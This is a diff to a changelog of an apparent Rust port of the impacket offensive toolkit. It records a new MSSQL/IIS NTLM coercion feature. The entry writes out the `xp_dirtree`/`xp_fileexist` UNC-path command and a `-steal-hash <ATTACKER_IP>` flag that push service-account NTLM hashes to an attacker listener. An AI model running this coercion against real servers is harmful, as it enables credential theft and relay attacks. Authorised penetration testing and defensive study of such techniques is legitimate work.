@@ -29,6 +29,15 @@ This project follows **Semantic Versioning 2.0.0 (SemVer)** and the exact change
     * Added full usage syntax and practical examples for `scan`, `cldap`, `kerbrute`, `audit`, `hosts`, and `creds` in `docs/COMMAND_REFERENCE.md`.
     * Enriched `print_usage()` in `bins/impacket-rs/src/main.rs` with `scan`, `cldap`, and `kerbrute`.
 
+2. Cross-Service IIS & MSSQL NTLM Coercion Engine (`crates/impacket-mssql::client` & `coerce`)
+
+    * **MSSQL UNC Path Coercion (`crates/impacket-mssql::client`)**:
+        * Implemented `coerce_unc_auth` on `MssqlClient` executing `EXEC master..xp_dirtree '<UNC>', 1, 1` with fallback to `EXEC master..xp_fileexist '<UNC>'`.
+        * Forces SQL Server instances and domain-joined IIS service accounts to send outbound NTLM authentication to attacker listeners or relay targets.
+    * **CLI Coercion Subcommands (`bins/impacket-rs`)**:
+        * Added `-steal-hash <ATTACKER_IP>` flag and interactive `steal_hash <IP>` REPL command to `impacket-rs mssqlclient`.
+        * Added `mssql` coercion method (`-method mssql`) to `impacket-rs coerce` for unified authentication coercion alongside EFSR, RPRN, FSRVP, and DFSNM.
+
 ---
 
 ## [v0.6.0] - 2026-11-19
